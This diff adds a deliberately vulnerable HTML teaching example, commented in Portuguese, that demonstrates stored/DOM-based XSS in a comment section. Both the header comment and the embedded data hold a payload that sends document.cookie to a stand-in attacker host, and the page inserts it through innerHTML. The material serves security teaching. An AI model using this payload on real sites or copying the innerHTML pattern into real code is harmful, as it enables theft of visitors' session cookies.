@@ -1,0 +1,45 @@
+<!--
+VULNERÁVEL — XSS Armazenado (Stored) / DOM-based
+
+Cenário: uma seção de comentários. O comentário do usuário é salvo no
+servidor e, ao ser exibido para QUALQUER outro visitante da página,
+é inserido via `innerHTML`. Isso faz o navegador interpretar o
+conteúdo como HTML/JS, não como texto puro.
+
+Diferente do XSS refletido, aqui o atacante só precisa injetar o
+payload UMA VEZ (ex.: como comentário) — depois disso, todo visitante
+da página é atacado automaticamente, sem precisar clicar em nenhum
+link malicioso.
+
+Payload de exemplo (salvo como um "comentário"):
+
+    Ótimo artigo! <img src=x onerror="fetch('https://atacante.com/roubo?c='+document.cookie)">
+
+Como <img src=x> falha ao carregar, o `onerror` dispara e executa o
+JS do atacante para todo mundo que abrir a página.
+-->
+<!DOCTYPE html>
+<html>
+<body>
+  <h2>Comentários</h2>
+  <div id="comments"></div>
+
+  <script>
+    // Dados vindos "do servidor" (normalmente via fetch/API) —
+    // aqui simulados para fins didáticos.
+    const commentsFromServer = [
+      "Muito bom!",
+      'Ótimo artigo! <img src=x onerror="fetch(\'https://atacante.com/roubo?c=\'+document.cookie)">'
+    ];
+
+    const container = document.getElementById("comments");
+
+    commentsFromServer.forEach(comment => {
+      const div = document.createElement("div");
+      // !!! VULNERÁVEL: innerHTML interpreta o conteúdo como HTML !!!
+      div.innerHTML = comment;
+      container.appendChild(div);
+    });
+  </script>
+</body>
+</html>
